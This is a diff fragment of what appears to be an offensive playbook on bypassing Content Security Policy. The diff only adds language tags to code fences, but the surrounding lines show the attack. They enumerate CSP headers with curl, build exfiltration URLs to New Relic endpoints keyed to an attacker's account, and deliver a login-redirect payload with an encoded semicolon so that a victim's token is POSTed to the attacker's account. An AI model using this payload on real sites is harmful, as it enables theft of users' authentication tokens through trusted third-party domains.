@@ -24,7 +24,7 @@ whitelisted domain → retrieve via 3rd-party service's own API. No CSP violatio
 
 ### Step 1 — Extract and Enum CSP
 
-```
+```bash
 curl -si https://target.example.com/ | grep -i content-security-policy
 
 # APM domains to look for:
@@ -48,7 +48,7 @@ fetch(`/api/${apiBase}/submit`, { body: sensitiveData });
 
 ### Step 3 — Construct Exfil URL
 
-```
+```text
 # New Relic BAM
 https://bam.nr-data.net/v1/accounts/{ATTACKER_ACCOUNT_ID}/events
 https://bam.eu01.nr-data.net/v1/accounts/{ATTACKER_ACCOUNT_ID}/events
@@ -62,7 +62,7 @@ URL-encode `;` (`%3B`) so app's URL parser treats as pathname.
 
 ### Step 4 — Deliver Payload
 
-```
+```text
 https://target.example.com/login?goto=https://bam.eu01.nr-data.net/v1/accounts/12345678/events%3BApi-Key=NRAK-XXXXXXXXXXXX
 # When victim authenticates, JS fires POST to New Relic w/ token in body
 ```
